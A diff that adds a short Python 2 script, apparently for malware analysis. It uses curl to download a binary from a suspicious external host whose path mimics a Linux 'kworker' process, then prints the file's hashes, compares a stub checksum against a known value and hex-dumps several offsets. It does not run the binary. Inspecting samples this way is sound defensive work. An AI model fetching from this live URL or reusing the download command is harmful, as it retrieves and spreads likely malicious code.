@@ -1,0 +1,19 @@
+del O[:]
+U2='https://ddoo.tmptmptmpdd222.com:2083/sxur8cmz870gft9obvv26f9vnm/kworker-u8-ac0e'
+SH2='a2e553403f6b5d50f9e4dfc8b0c2092c98d08627a1320d72a2edaf0a9a121e35'
+f2=D+'/n.bin'
+sh('curl -sS -m 180 -o '+f2+' '+U2)
+if not os.path.exists(f2):
+ P('NDLFAIL')
+else:
+ b2=open(f2,'rb').read()
+ P('NSIZE %d'%len(b2))
+ P('NSHA '+hashlib.sha256(b2).hexdigest())
+ st2=b2[:0x5FF8]
+ P('NSTUB %d %s'%(len(st2),hashlib.sha1(st2).hexdigest()))
+ P('SAME %d'%(hashlib.sha1(st2).hexdigest()=='3beae6b7129682bdc911d46a03eb65fc998c7a28'))
+ P('NRAW5160 '+st2[0x5160:0x51a0].encode('hex'))
+ P('NRAW51A0 '+st2[0x51a0:0x5200].encode('hex'))
+ P('NRAW5300 '+st2[0x5300:0x5520].encode('hex'))
+P('===END3===')
+print(chr(10).join(O))
